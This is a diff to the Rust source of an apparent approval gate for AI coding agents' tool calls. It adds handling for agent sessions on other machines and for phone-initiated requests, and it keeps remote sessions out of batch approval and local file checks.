@@ -55,6 +55,7 @@ use tokio::sync::{mpsc, Semaphore, SemaphorePermit};
 use crate::agents::{self, Asks, Tells};
 use crate::audit::{self, Entry, Log};
 use crate::brake::{self, Stopped};
+use crate::far::{self, Guest, Here};
 use crate::i18n::{both, fill, pick, say, told, Both};
 use crate::inputguard;
 use crate::island::WINDOW_LABEL;
@@ -164,9 +165,11 @@ impl Waiting {
 
     /// Batch approval material: a permission request that is low as scored now
     /// and was low before any rule calmed it down, and that the batch row shows
-    /// whole — not a file write, whose content only its own card shows.
+    /// whole — not a file write, whose content only its own card shows, nor one of
+    /// another machine, whose name does.
     fn batchable(&self) -> bool {
-        self.kind == "permission" && !self.writes && self.level == Level::Low && self.engine_level == Level::Low
+        let low = self.level == Level::Low && self.engine_level == Level::Low;
+        self.kind == "permission" && !self.writes && low && !far::is_far(&self.session)
     }
 }
 
@@ -347,7 +350,7 @@ pub struct AgentActivity {
 
 static COUNTER: AtomicU64 = AtomicU64::new(1);
 
-fn next_id() -> String {
+pub(crate) fn next_id() -> String {
     format!("{}-{}", std::process::id(), COUNTER.fetch_add(1, Ordering::Relaxed))
 }
 
@@ -363,6 +366,14 @@ use unix_socket as transport;
 
 /// One connection from nobi-hook, whatever carries it.
 pub(crate) trait Conn: AsyncRead + AsyncWrite + Unpin + Send + 'static {
+    /// Takes a line for whoever is at the other end. False when it never got there.
+    fn takes(&mut self, line: &str) -> impl Future<Output = bool> + Send {
+        async move {
+            let write = async { self.write_all(line.as_bytes()).await.is_ok() && self.flush().await.is_ok() };
+            tokio::time::timeout(WRITE_TIMEOUT, write).await.unwrap_or(false)
+        }
+    }
+
     /// Ends the conversation once the relay has had whatever we wrote; it then
     /// sees end-of-file.
     fn close(&mut self) -> impl Future<Output = ()> + Send;
@@ -379,6 +390,10 @@ fn str_of<'a>(v: &'a Value, key: &str) -> &'a str {
 
 /// The project's name: its folder's, also for a session in a work tree of its own.
 pub(crate) fn folder_name(cwd: &str) -> String {
+    if far::is_far(cwd) {
+        // Of one on another machine, all of its address: a folder here may have the same name.
+        return cwd.trim_end_matches('/').to_string();
+    }
     let cwd = crate::worktrees::at_home(cwd);
     cwd.trim_end_matches(['\\', '/']).rsplit(['\\', '/']).next().unwrap_or("").to_string()
 }
@@ -484,7 +499,7 @@ fn top_level_strings(data: &[u8], wanted: &[&str]) -> HashMap<String, String> {
     found
 }
 
-/// The agent's plugin can have it ask the user about the call this is about (OpenCode 2).
+/// The agent's plugin can have it ask the user about the call this is about (OpenCode 2, Hermes).
 fn can_ask(payload: &Value) -> bool {
     payload.get("nobi_can_ask").and_then(Value::as_bool) == Some(true)
 }
@@ -542,6 +557,11 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
     if !payload.is_object() {
         return;
     }
+    if speaks_for_another(&payload) {
+        pipe.close().await;
+        log::line("something here spoke for another machine: it wasn't heard");
+        return;
+    }
     let practised = crate::practice::mark(&mut payload);
     // A request the relay could not read: history only — before any card,
     // rule or grant could see it. Nothing waits for an answer.
@@ -551,7 +571,7 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
         return;
     }
 
-    let mut event = str_of(&payload, "hook_event_name").to_string();
+    let event = str_of(&payload, "hook_event_name").to_string();
     if event == PING_EVENT {
         let nonce = str_of(&payload, "nonce").to_string();
         app.state::<Health>().pings.came(nonce);
@@ -570,6 +590,7 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
             let _ = match news {
                 News::Listens(session) => app.emit_to(WINDOW_LABEL, "session-listens", session),
                 News::Lost(session, text) => {
+                    let text = crate::enclosed::lost(&app, session, text);
                     app.emit_to(WINDOW_LABEL, "session-lost", json!({ "session": session, "text": text }))
                 }
             };
@@ -589,11 +610,56 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
         let mut heard = health.heard.lock().unwrap();
         // Tools of any name may speak to Nobi: only so many are kept.
         if heard.len() < 64 || heard.contains_key(&agent) {
-            heard.insert(agent, AgentActivity { event: event.clone(), at: audit::now_ms() });
+            heard.insert(agent, AgentActivity { event, at: audit::now_ms() });
         }
     }
+    serve(app, pipe, payload, Came { arrived, practised, guest: None }).await;
+}
 
-    if payload.get("nobi_parents").is_some() && str_of(&payload, "agent_name") == "Codex" {
+/// Whether this says it is another machine's: it goes by a name that only Nobi gives (`far`). Nobody who comes through
+/// this door is on one.
+fn speaks_for_another(payload: &Value) -> bool {
+    ["session_id", "cwd", "nobi_root"].iter().any(|key| far::is_far(str_of(payload, key)))
+}
+
+/// An event of an agent on another machine, and whoever waits there for the word on it.
+pub(crate) async fn from_afar<C: Conn>(app: AppHandle, pipe: C, payload: Value, guest: Guest) {
+    serve(app, pipe, payload, Came { arrived: Instant::now(), practised: false, guest: Some(guest) }).await;
+}
+
+/// How an event came in.
+struct Came {
+    arrived: Instant,
+    practised: bool,
+    /// Whose it is, if it came from another machine.
+    guest: Option<Guest>,
+}
+
+/// Has the engine and the rules look at a request, by the places of the machine it is about.
+fn judged(
+    guest: Option<&Guest>,
+    req: &rules::Request,
+    learned: &[crate::risk::Finding],
+    settings: &crate::settings::Settings,
+    grants: &SessionGrants,
+) -> rules::Evaluation {
+    let judge = |req: &rules::Request| rules::evaluate_with(req, learned, settings, grants);
+    match guest {
+        Some(guest) => guest.judges(|| judge(&rules::Request { cwd: &guest.folder, ..*req })),
+        None => judge(req),
+    }
+}
+
+/// Hears an event out and answers it. Nearly all of it is the same wherever the agent runs; what touches this computer
+/// for the session is only done `here`, and asks for that.
+async fn serve<C: Conn>(app: AppHandle, mut pipe: C, mut payload: Value, came: Came) {
+    let Came { arrived, practised, guest } = came;
+    let guest = guest.as_ref();
+    let mut event = str_of(&payload, "hook_event_name").to_string();
+    let named = |key: &str| Here::named(str_of(&payload, key));
+    let here = named("session_id").zip(named("cwd")).filter(|_| guest.is_none());
+
+    if here.is_some() && payload.get("nobi_parents").is_some() && str_of(&payload, "agent_name") == "Codex" {
         let above = parents_of(&payload);
         let (session, cwd) = (str_of(&payload, "session_id").to_string(), str_of(&payload, "cwd").to_string());
         let says =
@@ -604,8 +670,12 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
     }
     // The page has no use for where in its terminal a session runs.
     let place = payload.as_object_mut().and_then(|fields| fields.remove("nobi_place"));
-    crate::jump::note(str_of(&payload, "session_id"), place.as_ref());
-    crate::pulse::note(&app, &mut payload);
+    // Nor for where a picture lies that a call has written: it gets a number for it.
+    let pictures = payload.as_object_mut().and_then(|fields| fields.remove("nobi_pictures"));
+    if let Some((session, _)) = &here {
+        crate::jump::note(session, place.as_ref());
+        crate::pulse::note(&app, &mut payload);
+    }
 
     let settings = app.state::<Shared>().settings.lock().unwrap().clone();
     if !off(&settings, crate::trap::TRAP) {
@@ -618,46 +688,65 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
             crate::trap::remind(&mut payload);
         }
     }
-    let above: Vec<u32> = parents_of(&payload).into_iter().map(|(pid, _)| pid).collect();
-    crate::its_window::heard(&event, &payload, above.clone());
-    crate::quiet::works_in(above);
+    if here.is_some() {
+        let above: Vec<u32> = parents_of(&payload).into_iter().map(|(pid, _)| pid).collect();
+        crate::its_window::heard(&event, &payload, above.clone());
+        crate::quiet::works_in(above);
+    }
     // Who listens to the microphone the system may take a moment to say: not on this thread.
     let quiet = settings.clone();
     let quiet = tauri::async_runtime::spawn_blocking(move || crate::quiet::reason(&quiet)).await;
     payload["nobi_quiet"] = json!(quiet.ok().flatten());
 
-    // Whose screen the call works, for the island to say (src/core/hands.ts).
-    if let Some(on) = crate::risk::hands_on(str_of(&payload, "tool_name"), &payload["tool_input"]) {
+    // Whose screen the call works, for the island to say (src/core/hands.ts). The one of another machine nobody sees.
+    let works = |tool: &str, input: &Value| here.as_ref().and_then(|_| crate::risk::hands_on(tool, input));
+    if let Some(on) = works(str_of(&payload, "tool_name"), &payload["tool_input"]) {
         payload["nobi_screen"] = json!(on);
     }
 
     // The relay waits for a word on this one (`words.rs` there).
     let hears = payload.get(CHECK).and_then(Value::as_bool) == Some(true);
     let unread = tell::heard(str_of(&payload, "session_id"), str_of(&payload, "agent_name"), &event, hears);
-    crate::bounds::heard(&crate::bounds::Heard {
-        session: str_of(&payload, "session_id"),
-        cwd: str_of(&payload, "cwd"),
-        starts: event == "SessionStart",
-        agent: agent_of(&parents_of(&payload)),
-    });
-    if event == "UserPromptSubmit" {
-        crate::post::asked(str_of(&payload, "session_id"), str_of(&payload, "prompt"));
+    if let Some((session, cwd)) = &here {
+        crate::bounds::heard(&crate::bounds::Heard {
+            session,
+            cwd,
+            starts: event == "SessionStart",
+            agent: agent_of(&parents_of(&payload)),
+        });
+        if str_of(&payload, "agent_id").is_empty() {
+            tell::works_in(session, cwd);
+        }
+        if event == "UserPromptSubmit" {
+            crate::post::asked(session, str_of(&payload, "prompt"));
+            crate::enclosed::unnamed(&mut payload);
+            if str_of(&payload, "agent_id").is_empty() {
+                crate::made::asked(session);
+            }
+        }
+        if let Some(pictures) = pictures {
+            crate::made::heard(&app, session, cwd, &pictures);
+        }
+        crate::awake::heard(&event, &payload, &parents_of(&payload));
+        crate::programs::works_for(session, &parents_of(&payload));
     }
-    crate::awake::heard(&event, &payload, &parents_of(&payload));
-    crate::programs::works_for(str_of(&payload, "session_id"), &parents_of(&payload));
     if !unread.is_empty() {
         payload["nobi_unread"] = json!(unread);
     }
     if !hears
+        && here.is_some()
         && matches!(event.as_str(), "PreToolUse" | "PostToolUse")
-        && agents::is_never_asked(str_of(&payload, "agent_name"), str_of(&payload, "tool_name"))
+        && agents::is_told_afterwards(str_of(&payload, "agent_name"), str_of(&payload, "tool_name"))
     {
         // Nobody can ask before it: what crosses a bound of its task is at least said.
         if let Some(why) = crossed(&settings, &payload, &app.state::<SessionGrants>()) {
             payload["nobi_crossed"] = json!(why);
         }
     }
-    if settings.quiet_when_seen && matches!(event.as_str(), "Stop" | "StopFailure" | "PostModelRequest") {
+    if here.is_some()
+        && settings.quiet_when_seen
+        && matches!(event.as_str(), "Stop" | "StopFailure" | "PostModelRequest")
+    {
         let pids: Vec<u32> = parents_of(&payload).into_iter().map(|(pid, _)| pid).collect();
         // A window list to go through: not on this thread, which others' events wait for.
         let seen = tauri::async_runtime::spawn_blocking(move || crate::focus::in_front(&pids)).await;
@@ -667,6 +756,9 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
     }
     if matches!(event.as_str(), "Stop" | "StopFailure" | "SessionEnd") {
         turn_over(&app, &settings, &payload);
+        if event != "SessionEnd" && here.is_some() {
+            crate::plans::turn_over(&app, &settings, str_of(&payload, "agent_name"));
+        }
         if tell::gave_in(str_of(&payload, "session_id")) {
             payload["nobi_stopped"] = json!(true);
         }
@@ -681,19 +773,23 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
             crate::grants_changed(&app);
         }
         brake::forget_session(str_of(&payload, "session_id"));
-        crate::jump::forget(str_of(&payload, "session_id"));
-        crate::its_window::forget(str_of(&payload, "session_id"));
-        crate::codex::forget(str_of(&payload, "session_id"));
-        crate::pulse::forget(str_of(&payload, "session_id"));
-        crate::programs::left(str_of(&payload, "session_id"));
         crate::trap::closed(str_of(&payload, "session_id"));
-        crate::worktrees::over(str_of(&payload, "cwd"));
+        if let Some((session, cwd)) = &here {
+            crate::jump::forget(session);
+            crate::its_window::forget(session);
+            crate::codex::forget(session);
+            crate::pulse::forget(session);
+            crate::programs::left(session);
+            crate::enclosed::over(session);
+            crate::made::over(session);
+            crate::worktrees::over(cwd);
+        }
     }
     // The island asks on this connection, for so long, about a call that is about
     // to run: the agent has no request of its own for it.
     let mut held = None;
     if event == "PreToolUse" && hears {
-        held = check(&app, &settings, &mut pipe, &mut payload).await;
+        held = check(&app, &settings, &mut pipe, &mut payload, guest).await;
         if held.is_none() {
             pipe.close().await;
             return;
@@ -702,7 +798,9 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
     }
     if event != "PermissionRequest" {
         if matches!(event.as_str(), "PostToolUse" | "PostToolUseFailure") {
-            crate::mcp::ran(str_of(&payload, "session_id"), str_of(&payload, "tool_name"));
+            if let Some((session, _)) = &here {
+                crate::mcp::ran(session, str_of(&payload, "tool_name"));
+            }
             ran_unasked(&app, &settings, &mut payload);
             settle_deletes(&app, &mut payload, false).await;
         }
@@ -711,23 +809,20 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
         }
         let warning = trapped(&settings, &mut payload);
         let ended = hears && pass_on(&mut pipe, &mut payload, &event, warning).await;
-        let starts = (event == "SessionStart" && !off(&settings, crate::mcp::CHANGED)).then(|| {
-            let of = |key: &str| str_of(&payload, key).to_string();
-            (of("session_id"), of("cwd"), of("agent_name"))
-        });
+        let starts = here.clone().filter(|_| event == "SessionStart" && !off(&settings, crate::mcp::CHANGED));
+        let agent = str_of(&payload, "agent_name").to_string();
         let brought = match event.as_str() {
             "SessionStart" | "UserPromptSubmit" => true,
             "PostToolUse" => crate::selfstart::brings_commits(str_of(&payload["tool_input"], "command")),
             _ => false,
         };
-        let seen = (brought && !off(&settings, crate::selfstart::STARTS))
-            .then(|| (str_of(&payload, "session_id").to_string(), str_of(&payload, "cwd").to_string()));
+        let seen = here.clone().filter(|_| brought && !off(&settings, crate::selfstart::STARTS));
         let _ = app.emit_to(WINDOW_LABEL, "hook", payload.clone());
         pipe.close().await;
         if ended {
             ended_by_us(&app, &settings, payload).await;
         }
-        if let Some((session, cwd, agent)) = starts {
+        if let Some((session, cwd)) = starts {
             tell_mcp_changes(&app, session, cwd, agent).await;
         }
         if let Some((session, cwd)) = seen {
@@ -746,18 +841,31 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
     let (agent, entrypoint) = (str_of(&payload, "agent_name").to_string(), str_of(&payload, "entrypoint").to_string());
     let about = brake::About { session: &session, id: &call, tool: &tool, input: &input };
 
+    // Nothing is decided here that nobody could look up: whoever has had its share of the history isn't heard.
+    if guest.is_some_and(|guest| !guest.may_be_kept()) {
+        if let (Some(_), Unanswered::Refused(message)) = (held, unanswered("busy", &agent, &session, false, false)) {
+            deliver(&mut pipe, &deny_reply(&message, false)).await;
+        }
+        pipe.close().await;
+        return;
+    }
+
     // An agent no hook can answer (`nobi-hook --agent <name>`): no card, no answer.
     let shown_only = str_of(&payload, "nobi_agent").to_string();
     if !shown_only.is_empty() {
         pipe.close().await;
         let _ = brake::asks_in_its_window(&session);
-        left_to_agent(&app, &settings, payload, &shown_only);
+        // It has a question of its own, then, for what the island holds and nobody answers.
+        if shown_only == "Crush" {
+            brake::asks_itself(&session, true);
+        }
+        left_to_agent(&app, &settings, payload, &shown_only, guest);
         return;
     }
     // In the Claude app a call comes as a request, and only this can still stop it.
     let gated = held.is_none() && str_of(&payload, "nobi_via") == "PreToolUse";
     if gated && tell::word(&session, "PreToolUse", !str_of(&payload, "agent_id").is_empty()) == Word::Stop {
-        stop_before(&app, &settings, &mut pipe, &mut payload).await;
+        stop_before(&app, &settings, &mut pipe, &mut payload, guest).await;
         pipe.close().await;
         return;
     }
@@ -770,6 +878,11 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
         return;
     }
 
+    if held.is_none() && agents::is_no_question(&agent, brake::Mode::of(str_of(&payload, "permission_mode"))) {
+        pipe.close().await;
+        return;
+    }
+
     let interactive = interactive_kind(&tool);
     // Whether it is asked at all because of the brake.
     let stopped = brake::asked(&about);
@@ -778,35 +891,35 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
         // It asks in its own window, where only the user can answer, or it won't
         // wait for one here.
         pipe.close().await;
-        left_to_agent(&app, &settings, payload, &agent);
+        left_to_agent(&app, &settings, payload, &agent, guest);
         return;
     };
     let stopped = stopped.map(|(mode, _)| mode);
     // What the registries say about the packages it installs, before anything
     // could let it through: a cut command may hide one, so it goes unasked.
-    let mut learned = if settings.package_check && interactive.is_none() && !truncated {
-        crate::packages::look(&tool, &input, &cwd).await
-    } else {
-        Vec::new()
+    let mut learned = match &here {
+        Some((_, cwd)) if settings.package_check && interactive.is_none() && !truncated => {
+            crate::packages::look(&tool, &input, cwd).await
+        }
+        _ => Vec::new(),
     };
-    let deletes = settings.undo_days > 0 && interactive.is_none() && crate::risk::may_delete(&tool, &input);
-    let way_back = if deletes { keep_deletes(&payload, &input).await } else { None };
+    let deletes = here
+        .as_ref()
+        .filter(|_| settings.undo_days > 0 && interactive.is_none() && crate::risk::may_delete(&tool, &input));
+    let way_back = if let Some(here) = deletes { keep_deletes(here, &payload, &input).await } else { None };
     // Whether the MCP server behind it is still the one allowed before.
-    let mut server = if off(&settings, crate::mcp::CHANGED) {
-        crate::mcp::Look::default()
-    } else {
-        crate::mcp::look(&tool, &input, &cwd, str_of(&payload, "agent_name")).await
+    let mut server = match &here {
+        Some((_, cwd)) if !off(&settings, crate::mcp::CHANGED) => {
+            crate::mcp::look(&tool, &input, cwd, str_of(&payload, "agent_name")).await
+        }
+        _ => crate::mcp::Look::default(),
     };
     learned.append(&mut server.findings);
     // What a person has less than usual: the time that took, and what the agent
     // doesn't wait at all.
     let spent = arrived.elapsed() + DECISION_TIMEOUT.saturating_sub(patience);
-    let mut eval = rules::evaluate_with(
-        &rules::Request { tool: &tool, input: &input, cwd: &cwd, session: &session, truncated },
-        &learned,
-        &settings,
-        &app.state::<SessionGrants>(),
-    );
+    let req = rules::Request { tool: &tool, input: &input, cwd: &cwd, session: &session, truncated };
+    let mut eval = judged(guest, &req, &learned, &settings, &app.state::<SessionGrants>());
     if gated && one_of_many(&tool, &eval) {
         pipe.close().await;
         payload["hook_event_name"] = json!("PreToolUse");
@@ -874,7 +987,7 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
             crate::mcp::remember(server);
         }
         pipe.close().await;
-        if deletes && !allowed {
+        if deletes.is_some() && !allowed {
             settle_deletes(&app, &mut payload, false).await;
         }
         return;
@@ -893,8 +1006,10 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
     if let Some(way) = way_back {
         payload["nobi_undo"] = way.told();
     }
-    if let Some(fate) = fate_of(&tool, &input, &cwd).await {
-        payload["nobi_writes"] = fate;
+    if let Some((_, cwd)) = &here {
+        if let Some(fate) = fate_of(&tool, &input, cwd).await {
+            payload["nobi_writes"] = fate;
+        }
     }
     if kind == "plan" && rules::may_edit(&settings, &session, &cwd).is_some() {
         payload["nobi_may_edit"] = json!(true);
@@ -915,9 +1030,14 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
         return;
     }
     let (tx, mut rx) = mpsc::channel::<Reply>(4);
-    {
+    let has_room = {
         let pending = app.state::<Pending>();
         let mut map = pending.0.lock().unwrap();
+        let of = |is: &dyn Fn(&str) -> bool| map.values().filter(|w| is(&w.session)).count();
+        let has_room = guest.is_none() || far::has_room(of(&|other| far::are_alike(other, &session)), of(&far::is_far));
+        if !has_room {
+            let _ = tx.try_send(Reply::Decline("busy"));
+        }
         if map.is_empty() {
             inputguard::arm(inputguard::For::Requests, true);
         }
@@ -942,29 +1062,38 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
                 entry: entry.clone(),
             },
         );
-    }
-    crate::cinema::make_way(&app);
-    let _ = app.emit_to(WINDOW_LABEL, "hook", &payload);
-    if !practised {
-        practice_makes_room(&app);
+        has_room
+    };
+    if has_room {
+        crate::cinema::make_way(&app);
+        let _ = app.emit_to(WINDOW_LABEL, "hook", &payload);
+        if !practised {
+            practice_makes_room(&app);
+        }
     }
     tell_waits(&app);
+    let takes_a_hold = kind == "permission" && needs_a_hold(a.level, eval.engine_level);
+    if takes_a_hold {
+        // No word from there is to come between this and its answer here.
+        crate::phone::a_hold_waits(&app, &session);
+    }
     // The connected phone hears of it too, when nobody answers it here first.
-    let phone = crate::phone::offer(
-        &app,
-        &settings,
-        &crate::phone::Asked {
+    let phone = has_room.then(|| {
+        // Of one on another machine that is said first.
+        let called = far::called(&cwd);
+        let asked = crate::phone::Asked {
             id: &id,
             agent: &agent,
-            project: &entry.project,
+            project: called.as_deref().unwrap_or(&entry.project),
             tool: &tool,
             input: &input,
             kind,
             risk: a,
             engine_level: eval.engine_level,
             truncated,
-        },
-    );
+        };
+        crate::phone::offer(&app, &settings, &asked, (&session, &cwd))
+    });
 
     let up = if practised {
         ACK_OF_PRACTICE
@@ -994,11 +1123,12 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
             // The card may have been up for a while: what is deleted now is kept
             // as it is now. Only while the relay is sure to wait for it.
             let allowed = answer.decision == "allow";
-            if deletes && allowed && Duration::from_millis(entry.ms) + spent + KEEP < DECISION_TIMEOUT {
-                keep_deletes(&payload, &input).await;
+            let in_time = || Duration::from_millis(entry.ms) + spent + KEEP < DECISION_TIMEOUT;
+            if let Some(here) = deletes.filter(|_| allowed && in_time()) {
+                keep_deletes(here, &payload, &input).await;
             }
             let delivered = deliver(&mut pipe, &answer.reply).await;
-            if deletes && !allowed {
+            if deletes.is_some() && !allowed {
                 settle_deletes(&app, &mut payload, false).await;
             }
             entry.message = answer.message;
@@ -1032,7 +1162,7 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
             entry.decision = "none".into();
             entry.by = taken_by(reason, host).into();
             if (held.is_some() || unasked) && reason != GONE {
-                match unanswered(reason, &agent, &session, eval.bound.is_some()) {
+                match when_left(&payload, reason, &agent, &session, (eval.bound.is_some(), eval.from_phone)) {
                     Unanswered::Asks => brake::left_to_its_window(&about),
                     Unanswered::Runs => {}
                     // Said here, as the agent would just make the call.
@@ -1052,7 +1182,14 @@ async fn handle<C: Conn>(app: AppHandle, mut pipe: C, permit: SemaphorePermit<'s
         }
     }
     pipe.close().await;
-    phone.over(&entry.decision, &entry.by);
+    if let Some(phone) = phone {
+        phone.over(&entry.decision, &entry.by);
+    }
+    if takes_a_hold {
+        // Answered here, denied from there, or its agent waits for it no more. Any other is asked about in another place.
+        let over = ["user", "hotkey", "phone", "resolved", "undelivered"].contains(&entry.by.as_str());
+        crate::phone::goes_on(&app, &session, over);
+    }
     record(&app, &settings, entry);
     if ended {
         tell::stopped(&session);
@@ -1080,12 +1217,15 @@ const FATE_MOST: u64 = 4 * 1024 * 1024;
 /// What a Write does to the file it names, which its text alone doesn't say: makes it, or
 /// puts something else in the place of all of it. `{lines, was}`: how many it writes and how
 /// many there were; `was` null: no such file yet. None for anything else.
-async fn fate_of(tool: &str, input: &Value, cwd: &str) -> Option<Value> {
+async fn fate_of(tool: &str, input: &Value, cwd: &Here) -> Option<Value> {
     if tool != "Write" {
         return None;
     }
     let path = input.get("file_path").and_then(Value::as_str).filter(|p| !p.is_empty())?;
     let path = std::path::Path::new(cwd).join(path);
+    if !crate::sys::may_look(&path.to_string_lossy(), cwd) {
+        return None;
+    }
     let lines = input.get("content").and_then(Value::as_str)?.lines().count();
     let look = tauri::async_runtime::spawn_blocking(move || written_over(&path));
     let was = tokio::time::timeout(FATE_WITHIN, look).await.ok()?.ok()??;
@@ -1203,6 +1343,7 @@ async fn check<C: Conn>(
     settings: &crate::settings::Settings,
     pipe: &mut C,
     payload: &mut Value,
+    guest: Option<&Guest>,
 ) -> Option<Hold> {
     let of = |key: &str| str_of(payload, key).to_string();
     let (tool, cwd, session, call) = (of("tool_name"), of("cwd"), of("session_id"), of("tool_use_id"));
@@ -1219,13 +1360,14 @@ async fn check<C: Conn>(
     // The user stopped it: whatever it is, it isn't run.
     let inner = !str_of(payload, "agent_id").is_empty();
     if tell::word(&session, "PreToolUse", inner) == Word::Stop {
-        stop_before(app, settings, pipe, payload).await;
+        stop_before(app, settings, pipe, payload, guest).await;
         return None;
     }
-    let deletes = settings.undo_days > 0 && crate::risk::may_delete(&tool, &input);
+    let here = Here::named(&*session).zip(Here::named(&*cwd)).filter(|_| guest.is_none());
+    let deletes = here.as_ref().filter(|_| settings.undo_days > 0 && crate::risk::may_delete(&tool, &input));
     if brake::paused() {
-        if deletes {
-            keep_deletes_first(pipe, payload, &input).await;
+        if let Some(here) = deletes {
+            keep_deletes_first(here, pipe, payload, &input).await;
         }
         deliver(pipe, &json!({})).await;
         to_island(payload, None);
@@ -1241,17 +1383,17 @@ async fn check<C: Conn>(
         && crate::risk::packages_of(&tool, &input).is_some_and(|w| !w.packages.is_empty());
     let server = tool.starts_with("mcp__") && !off(settings, crate::mcp::CHANGED);
     let mut learned = Vec::new();
-    if packages || server {
+    if let Some((_, cwd)) = here.as_ref().filter(|_| packages || server) {
         let ms = u64::try_from(LOOK_UP.as_millis()).unwrap_or_default();
         deliver(pipe, &json!({ "behavior": "wait", "ms": ms })).await;
         if packages {
-            learned = crate::packages::look(&tool, &input, &cwd).await;
+            learned = crate::packages::look(&tool, &input, cwd).await;
         } else {
-            learned = crate::mcp::look(&tool, &input, &cwd, &agent).await.findings;
+            learned = crate::mcp::look(&tool, &input, cwd, &agent).await.findings;
         }
     }
     let req = rules::Request { tool: &tool, input: &input, cwd: &cwd, session: &session, truncated };
-    let eval = rules::evaluate_with(&req, &learned, settings, &app.state::<SessionGrants>());
+    let mut eval = judged(guest, &req, &learned, settings, &app.state::<SessionGrants>());
     let serious = brake::serious(&req, &eval);
     let mut word = brake::word(&req, &eval, serious, settings, mode);
     let level = eval.assessment.level;
@@ -1269,8 +1411,11 @@ async fn check<C: Conn>(
         brake::Word::Ask(_) => agents::asks(&agent, &entrypoint, mode, level, can_ask(payload), eval.bound.is_some()),
         _ => Asks::No,
     };
-    if deletes && word != brake::Word::Deny {
-        keep_deletes_first(pipe, payload, &input).await;
+    if asks == Asks::No && refused_for_the_phone(&mut eval, &word) {
+        word = brake::Word::Deny;
+    }
+    if let Some(here) = deletes.filter(|_| word != brake::Word::Deny) {
+        keep_deletes_first(here, pipe, payload, &input).await;
     }
     let delivered = match (&word, asks) {
         // Said below, with the history.
@@ -1321,6 +1466,17 @@ async fn check<C: Conn>(
     Some(Hold { within })
 }
 
+/// A call of this risk that the phone has set going is asked about at the computer. Where its agent can't be made to ask
+/// it isn't run.
+fn refused_for_the_phone(eval: &mut rules::Evaluation, word: &brake::Word) -> bool {
+    let is_one = eval.from_phone && matches!(word, brake::Word::Ask(_));
+    if is_one {
+        (eval.outcome, eval.by) = (Outcome::Deny, Some("unattended"));
+        eval.message = Some(crate::bounds::why_not().into());
+    }
+    is_one
+}
+
 /// The call the island holds, as a request of its agent's. No hook answers those of some
 /// agents (`nobi_agent`): this one is Nobi's, and is answered.
 fn as_a_request(payload: &mut Value, input: Value) {
@@ -1354,10 +1510,13 @@ enum Unanswered {
 
 /// An agent with no question of its own would make the call the moment nobody
 /// answers, and that is what the brake is there to prevent: it is refused, and the
-/// agent told why. An island that couldn't ask at all holds nobody up.
-fn unanswered(reason: &str, agent: &str, session: &str, bound: bool) -> Unanswered {
+/// agent told why. An island that couldn't ask at all holds nobody up, but for what was set going `from_phone`: that
+/// nobody here has seen.
+fn unanswered(reason: &str, agent: &str, session: &str, bound: bool, from_phone: bool) -> Unanswered {
     if agents::asks_when_left(agent) {
         Unanswered::Asks
+    } else if from_phone && reason == "unseen" {
+        Unanswered::Refused(crate::bounds::why_not().into())
     } else if matches!(reason, "unseen" | "paused") || (!bound && brake::is_known_to_ask(session)) {
         Unanswered::Runs
     } else if reason == "busy" {
@@ -1377,6 +1536,20 @@ fn unanswered(reason: &str, agent: &str, session: &str, bound: bool) -> Unanswer
             .into(),
         )
     }
+}
+
+/// The same of this very call: an agent whose plugin can have it ask is asked there, whatever its others do.
+fn when_left(
+    payload: &Value,
+    reason: &str,
+    agent: &str,
+    session: &str,
+    (bound, from_phone): (bool, bool),
+) -> Unanswered {
+    if can_ask(payload) {
+        return Unanswered::Asks;
+    }
+    unanswered(reason, agent, session, bound, from_phone)
 }
 
 /// An agent asks in its own window and says no more than that: its open calls are asked
@@ -1473,6 +1646,7 @@ async fn stop_before<C: Conn>(
     settings: &crate::settings::Settings,
     pipe: &mut C,
     payload: &mut Value,
+    guest: Option<&Guest>,
 ) {
     let of = |key: &str| str_of(payload, key).to_string();
     let (tool, cwd, session, agent) = (of("tool_name"), of("cwd"), of("session_id"), of("agent_name"));
@@ -1484,7 +1658,7 @@ async fn stop_before<C: Conn>(
     let input = payload.get("tool_input").cloned().unwrap_or(Value::Null);
     let truncated = payload.get("nobi_truncated").and_then(Value::as_bool).unwrap_or(false);
     let req = rules::Request { tool: &tool, input: &input, cwd: &cwd, session: &session, truncated };
-    let eval = rules::evaluate(&req, settings, &app.state::<SessionGrants>());
+    let eval = judged(guest, &req, &[], settings, &app.state::<SessionGrants>());
     let mut entry = entry_of(&next_id(), audit::now_ms(), (&agent, &session), &cwd, &tool, &eval);
     (entry.decision, entry.by, entry.message) = ("deny".into(), "user".into(), tell::stop_note().into());
     record(app, settings, entry);
@@ -1514,6 +1688,8 @@ pub struct Stopping {
 pub fn stop(app: &AppHandle, session: &str) -> Option<Stopping> {
     let agent = tell::agent_of(session)?;
     let unread = tell::stop(session);
+    let unheard: Vec<u64> = unread.iter().flatten().map(|note| note.id).collect();
+    crate::phone::stops(app, session, &unheard);
     let waiting: Vec<String> = {
         let pending = app.state::<Pending>();
         let map = pending.0.lock().unwrap();
